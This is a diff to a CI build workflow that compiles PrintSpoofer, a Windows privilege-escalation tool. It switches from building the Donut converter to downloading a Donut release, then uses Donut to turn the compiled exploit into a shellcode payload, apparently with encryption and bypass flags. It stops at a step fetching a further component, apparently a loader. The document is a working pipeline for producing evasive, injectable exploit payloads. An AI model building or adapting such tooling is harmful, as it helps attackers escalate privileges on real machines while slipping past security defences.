@@ -83,25 +83,27 @@ jobs:
       - name: Compile payload
         run: msbuild PrintSpoofer.sln /m /v:m /p:Configuration=Release /p:Platform=x64 /p:PlatformToolset=v143 /p:RuntimeLibrary=MultiThreaded /p:BufferSecurityCheck=false
 
-      - uses: ilammy/msvc-dev-cmd@v1
-        with:
-          arch: x64
-
-      - name: Build Donut
+      - name: Fetch Donut
         shell: pwsh
         run: |
-          git clone --depth 1 https://github.com/TheWover/donut.git
-          cd donut
-          nmake -f Makefile.msvc
-          if (-not (Test-Path donut.exe)) { throw "donut build failed" }
+          Invoke-WebRequest https://github.com/TheWover/donut/releases/download/v1.1/donut_v1.1.zip -OutFile donut.zip
+          Expand-Archive donut.zip -DestinationPath donut -Force
+          $d = Get-ChildItem donut -Recurse -Filter donut.exe | Select-Object -First 1
+          if (-not $d) { throw "donut.exe missing from archive" }
+          Copy-Item $d.FullName .\donut.exe
+          .\donut.exe -h 2>&1 | Select-Object -First 3
 
       - name: Make shellcode
         shell: pwsh
         run: |
           Copy-Item x64\Release\PrintSpoofer.exe .\pr.exe
-          .\donut\donut.exe -a 2 -e 3 -b 2 -k -f 1 -o payload.bin pr.exe
+          .\donut.exe -a 2 -e 3 -b 2 -k -f 1 -o payload.bin pr.exe
           if (-not (Test-Path payload.bin)) { throw "donut produced nothing" }
           Get-Item payload.bin | Format-Table Name,Length
+
+      - uses: ilammy/msvc-dev-cmd@v1
+        with:
+          arch: x64
 
       - name: Get Charon
         shell: pwsh
